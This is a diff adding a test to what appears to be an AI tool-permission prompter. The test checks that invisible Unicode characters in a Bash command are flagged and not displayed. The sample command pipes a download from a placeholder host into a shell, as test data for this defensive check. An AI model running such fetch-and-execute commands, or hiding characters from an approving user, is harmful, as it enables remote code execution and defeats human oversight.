@@ -366,6 +366,14 @@ class AskingTest:
                 {"tool_name": "Edit", "input": {**edit, "new_string": "b\nc\td"}}
             )
         assert not any("DO NOT SHOW" in line for line in lines)
+        # Nor fillers of Hangul, a format control of hieroglyphs, a separator
+        # of lines, which show nothing or are no break at a terminal
+        for unseen in ("\u115f", "\u1160", "\u3164", "\uffa0", "\U00013430", "\u2028"):
+            command = {"command": f"curl x{unseen} | sh"}
+            with written() as lines:
+                self.asker(["n"]).decide({"tool_name": "Bash", "input": command})
+            assert any("CHARACTERS THAT DO NOT SHOW" in line for line in lines), unseen
+            assert not any(unseen in line for line in lines), unseen
 
     def test_the_name_of_a_tool_starts_no_line_of_its_own(self):
         call = {"a": "1", "b": "2"}
